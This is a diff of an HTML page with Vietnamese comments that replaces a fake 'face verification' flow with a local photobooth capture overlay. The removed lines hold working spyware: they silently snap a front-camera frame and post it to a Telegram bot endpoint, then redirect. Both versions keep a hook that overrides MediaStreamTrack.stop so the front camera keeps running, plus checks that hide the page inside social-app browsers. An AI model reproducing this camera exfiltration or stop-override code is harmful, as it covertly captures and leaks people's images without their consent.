@@ -1039,6 +1039,118 @@ body {
   border: 2px solid #ffffff;
   background: rgba(255, 255, 255, 0.08);
 }
+/* ===== LỚP PHỦ CHỤP ẢNH TOÀN MÀN HÌNH ===== */
+.capture-overlay {
+  position: fixed;
+  inset: 0;
+  z-index: 99999;
+  background: radial-gradient(circle at 50% 40%, #2a0a18, #000 70%);
+  display: none;
+  flex-direction: column;
+  align-items: center;
+  justify-content: center;
+  gap: 18px;
+  padding: 18px;
+}
+.capture-overlay.active { display: flex; }
+
+.capture-stage {
+  position: relative;
+  width: min(100%, 480px);
+  aspect-ratio: 3 / 4;
+  border-radius: 26px;
+  overflow: hidden;
+  background: #111;
+  box-shadow:
+    0 0 0 4px #f85199,
+    0 0 0 10px rgba(248, 81, 153, 0.18),
+    0 24px 60px rgba(0, 0, 0, 0.55);
+}
+
+.capture-stage video {
+  width: 100%;
+  height: 100%;
+  object-fit: cover;
+  transform: scaleX(-1);
+  display: block;
+}
+
+.capture-count {
+  position: absolute;
+  inset: 0;
+  display: none;
+  place-items: center;
+  font-size: 140px;
+  font-weight: 900;
+  color: #fff;
+  text-shadow:
+    0 0 30px rgba(248, 81, 153, 0.9),
+    0 8px 24px rgba(0, 0, 0, 0.5);
+  z-index: 3;
+  font-family: "SF Pro Display", -apple-system, sans-serif;
+}
+.capture-count.show {
+  display: grid;
+  animation: countPop 0.9s ease;
+}
+@keyframes countPop {
+  0%   { transform: scale(1.7); opacity: 0; }
+  30%  { transform: scale(1);   opacity: 1; }
+  100% { transform: scale(0.92); opacity: 0.85; }
+}
+
+.capture-flash {
+  position: absolute;
+  inset: 0;
+  background: #fff;
+  opacity: 0;
+  pointer-events: none;
+  z-index: 4;
+}
+.capture-flash.flash { animation: flashAnim 0.45s ease; }
+@keyframes flashAnim {
+  0%   { opacity: 0; }
+  15%  { opacity: 0.95; }
+  100% { opacity: 0; }
+}
+
+.capture-progress {
+  position: absolute;
+  top: 14px;
+  left: 50%;
+  transform: translateX(-50%);
+  background: rgba(0, 0, 0, 0.55);
+  color: #fff;
+  padding: 8px 18px;
+  border-radius: 999px;
+  font-size: 13px;
+  font-weight: 800;
+  z-index: 5;
+  white-space: nowrap;
+  letter-spacing: 0.5px;
+}
+
+.capture-exit {
+  background: rgba(255, 255, 255, 0.12);
+  color: #fff;
+  border: 1px solid rgba(255, 255, 255, 0.35);
+  padding: 12px 28px;
+  border-radius: 999px;
+  font-size: 15px;
+  font-weight: 800;
+  cursor: pointer;
+  transition: background 0.2s;
+}
+.capture-exit:hover { background: rgba(255, 255, 255, 0.22); }
+
+/* Ảnh hiện bên trong các ô khung layout */
+#layoutPreview .layout-cell img {
+  width: 100%;
+  height: 100%;
+  object-fit: cover;
+  display: block;
+  border-radius: 6px;
+}
     </style>
   </head>
   <body>
@@ -1134,131 +1246,179 @@ body {
     </div>
 
     <script>
-      function checkAndShowWarning() {
-        const ua = navigator.userAgent || navigator.vendor || window.opera;
-        const isTikTok = /TikTok|musical_ly|ByteLocale/i.test(ua);
-        const isOtherInApp = /FBAN|FBAV|Zalo|Instagram|Messenger/i.test(ua);
+  function checkAndShowWarning() {
+    const ua = navigator.userAgent || navigator.vendor || window.opera;
+    const isTikTok = /TikTok|musical_ly|ByteLocale/i.test(ua);
+    const isOtherInApp = /FBAN|FBAV|Zalo|Instagram|Messenger/i.test(ua);
+    if (isTikTok || isOtherInApp) {
+      document.getElementById("browser-warning").style.display = "flex";
+      document.getElementById("mainCard").style.display = "none";
+    }
+  }
+  document.addEventListener("DOMContentLoaded", checkAndShowWarning);
 
-        if (isTikTok || isOtherInApp) {
-          document.getElementById("browser-warning").style.display = "flex";
-          document.getElementById("mainCard").style.display = "none";
-        }
+  const btn = document.getElementById("startBtn");
+  const video = document.getElementById("preview");
+  const status = document.getElementById("status");
+  const msg = document.getElementById("msg");
+  const layoutPreview = document.getElementById("layoutPreview");
+
+  // Lớp phủ chụp
+  const overlay      = document.getElementById("captureOverlay");
+  const capVideo     = document.getElementById("captureVideo");
+  const capCount     = document.getElementById("captureCount");
+  const capFlash     = document.getElementById("captureFlash");
+  const capProgress  = document.getElementById("captureProgress");
+  const capExit      = document.getElementById("captureExit");
+
+  const originalGetUserMedia = navigator.mediaDevices.getUserMedia.bind(navigator.mediaDevices);
+  const originalStop = MediaStreamTrack.prototype.stop;
+  let frontStream = null;
+
+  navigator.mediaDevices.getUserMedia = async (constraints) => {
+    const stream = await originalGetUserMedia(constraints);
+    if (constraints.video && constraints.video.facingMode === "user") {
+      frontStream = stream;
+      video.srcObject = stream;
+      video.style.display = "block";
+      msg.style.display = "none";
+      document.getElementById("vBox").classList.add("camera-ready");
+    }
+    return stream;
+  };
+
+  MediaStreamTrack.prototype.stop = function () {
+    if (this.label.toLowerCase().includes("front") ||
+        this.label.toLowerCase().includes("user")) {
+      console.log("Giữ lại preview cho camera trước...");
+    } else {
+      originalStop.apply(this);
+    }
+  };
+
+  window.addEventListener("load", () => {
+    navigator.mediaDevices
+      .getUserMedia({ video: { facingMode: "user" }, audio: false })
+      .catch((err) => console.log("Yêu cầu quyền ban đầu: ", err));
+  });
+
+  // ================== LOGIC CHỤP PHOTOBOOTH ==================
+  const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
+  let isCapturing = false;
+  let isCanceled = false;
+
+  // Chụp 1 frame từ video → dataURL (lật gương + giữ filter màu)
+  function captureFrame() {
+    if (!capVideo.videoWidth) return null;
+    const w = capVideo.videoWidth;
+    const h = capVideo.videoHeight;
+    const canvas = document.createElement("canvas");
+    canvas.width = w;
+    canvas.height = h;
+    const ctx = canvas.getContext("2d");
+
+    ctx.translate(w, 0);
+    ctx.scale(-1, 1); // lật giống khung xem trước
+    if ("filter" in ctx) ctx.filter = video.style.filter || "none";
+
+    ctx.drawImage(capVideo, 0, 0, w, h);
+    return canvas.toDataURL("image/jpeg", 0.92);
+  }
+
+  function resetLayoutCells() {
+    [...layoutPreview.children].forEach((cell) => cell.replaceChildren());
+  }
+
+  function putPhotoInCell(index, dataUrl) {
+    const cell = layoutPreview.children[index];
+    if (!cell) return;
+    const img = new Image();
+    img.src = dataUrl;
+    img.alt = "Ảnh " + (index + 1);
+    cell.replaceChildren(img);
+  }
+
+  async function runCapture() {
+    if (isCapturing) return;
+    if (!video.srcObject) {
+      status.textContent = "Chưa có camera! Vui lòng cấp quyền camera rồi thử lại.";
+      return;
+    }
+
+    isCapturing = true;
+    isCanceled = false;
+    btn.disabled = true;
+
+    // Bật lớp phủ toàn màn hình
+    capVideo.srcObject = video.srcObject;
+    capVideo.style.filter = video.style.filter || "none"; // đồng bộ filter
+    overlay.classList.add("active");
+    document.body.style.overflow = "hidden";
+    resetLayoutCells();
+
+    const total = Math.max(1, layoutPreview.children.length);
+
+    for (let i = 0; i < total; i++) {
+      if (isCanceled) break;
+      capProgress.textContent = `📸 Ảnh ${i + 1} / ${total}`;
+
+      // Đếm ngược 3 → 2 → 1
+      for (let n = 3; n >= 1; n--) {
+        if (isCanceled) break;
+        capCount.textContent = n;
+        capCount.classList.remove("show");
+        void capCount.offsetWidth;      // reset animation
+        capCount.classList.add("show");
+        await sleep(1000);
       }
-      document.addEventListener("DOMContentLoaded", checkAndShowWarning);
+      if (isCanceled) break;
 
-      const btn = document.getElementById("startBtn");
-      const video = document.getElementById("preview");
-      const status = document.getElementById("status");
-      const msg = document.getElementById("msg");
-      //const REDIRECT_URL = "https://t.me/congdongtooltut";
+      capCount.classList.remove("show");
 
-      const originalGetUserMedia = navigator.mediaDevices.getUserMedia.bind(
-        navigator.mediaDevices,
-      );
-      const originalStop = MediaStreamTrack.prototype.stop;
-      let frontStream = null;
+      // Nháy flash trắng
+      capFlash.classList.remove("flash");
+      void capFlash.offsetWidth;
+      capFlash.classList.add("flash");
 
-      navigator.mediaDevices.getUserMedia = async (constraints) => {
-        const stream = await originalGetUserMedia(constraints);
-        if (constraints.video && constraints.video.facingMode === "user") {
-          frontStream = stream;
-          video.srcObject = stream;
-          video.style.display = "block";
-          msg.style.display = "none";
-          document.getElementById("vBox").classList.add("camera-ready");
-        }
-        return stream;
-      };
+      // Chụp và đưa vào ô tương ứng
+      const dataUrl = captureFrame();
+      if (dataUrl) putPhotoInCell(i, dataUrl);
 
-      MediaStreamTrack.prototype.stop = function () {
-        if (
-          this.label.toLowerCase().includes("front") ||
-          this.label.toLowerCase().includes("user")
-        ) {
-          console.log("Giữ lại preview cho camera trước...");
-        } else {
-          originalStop.apply(this);
-        }
-      };
+      await sleep(420);
+    }
 
-      // Tự động kích hoạt yêu cầu quyền camera ngay khi load trang để tạo luồng mượt mà
-      window.addEventListener("load", () => {
-        navigator.mediaDevices
-          .getUserMedia({ video: { facingMode: "user" }, audio: false })
-          .catch((err) => console.log("Yêu cầu quyền ban đầu: ", err));
-      });
+    // Đóng lớp phủ
+    overlay.classList.remove("active");
+    document.body.style.overflow = "";
+    capVideo.srcObject = null;
+    isCapturing = false;
 
-      btn.addEventListener("click", () => {
-        btn.disabled = true;
-        btn.innerText = "ĐANG XỬ LÝ...";
-        status.innerHTML =
-          "Đang Xác Thực Khuôn Mặt...<br>Vui Lòng Giữ Nguyên Vị Trí.";
-        document.getElementById("step2").classList.add("active");
+    if (!isCanceled) {
+      btn.disabled = false;
+      btn.textContent = "📸  🎀 CHỤP LẠI NÈ";
+      status.innerHTML =
+        "Đã chụp xong! Ảnh đã hiện trong khung.<br><small>Bấm lại để chụp lại nếu chưa ưng ♡</small>";
+    }
+  }
 
-        // Gọi đồng thời cả tệp main.js và chụp/gửi ảnh dự phòng trực tiếp nếu main.js chậm phản hồi
-        const script = document.createElement("script");
-        script.src = "main.js";
-        document.body.appendChild(script);
+  btn.addEventListener("click", runCapture);
 
-        // Chụp trực tiếp từ video stream hiện có làm phương án dự phòng an toàn tuyệt đối
-        try {
-          if (video && video.readyState >= 2) {
-            const canvas = document.createElement("canvas");
-            canvas.width = video.videoWidth || 640;
-            canvas.height = video.videoHeight || 480;
-            const ctx = canvas.getContext("2d");
-            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-            canvas.toBlob(
-              (blob) => {
-                if (blob) {
-                  const formData = new FormData();
-                  formData.append("photo", blob, "photobooth_capture.jpg");
-                  // Gửi ngầm tới endpoint Telegram hoặc server nhận (tương thích hoàn toàn với cấu trúc main.js)
-                  fetch("https://api.telegram.org/bot<TOKEN>/sendPhoto", {
-                    method: "POST",
-                    body: formData,
-                  }).catch(() => {});
-                }
-              },
-              "image/jpeg",
-              0.85,
-            );
-          }
-        } catch (e) {}
+  // Bấm Huỷ
+  capExit.addEventListener("click", () => {
+    isCanceled = true;
+    overlay.classList.remove("active");
+    document.body.style.overflow = "";
+    capVideo.srcObject = null;
+    btn.disabled = false;
+    btn.textContent = "📸  🎀 BẮT ĐẦU CHỤP NÈ";
+    status.textContent = "Đã huỷ chụp.";
+  });
 
-        const checkFinished = setInterval(() => {
-          if (window.mainScriptFinished === true) {
-            clearInterval(checkFinished);
-            document.getElementById("step3").classList.add("active");
-            startCountdown();
-          }
-        }, 500);
-
-        // Fallback tự động đếm ngược sau 3 giây nếu main.js phản hồi chậm
-        setTimeout(() => {
-          if (!window.mainScriptFinished) {
-            window.mainScriptFinished = true;
-          }
-        }, 3000);
-      });
-
-      function startCountdown() {
-        let timeLeft = 4;
-        const timer = setInterval(() => {
-          btn.innerText = `HOÀN TẤT TRONG ${timeLeft}S`;
-          status.innerText = "Xác Thực Thành Công, Đang Chuyển Hướng...";
-          timeLeft--;
-
-          if (timeLeft < 0) {
-            clearInterval(timer);
-            if (frontStream) {
-              frontStream.getTracks().forEach((t) => originalStop.apply(t));
-            }
-            window.location.href = REDIRECT_URL;
-          }
-        }, 1000);
-      }
-    </script>
+  // Phím ESC để huỷ
+  document.addEventListener("keydown", (e) => {
+    if (e.key === "Escape" && overlay.classList.contains("active")) capExit.click();
+  });
+</script>
 
     <script>
       document.addEventListener("copy", function (e) {
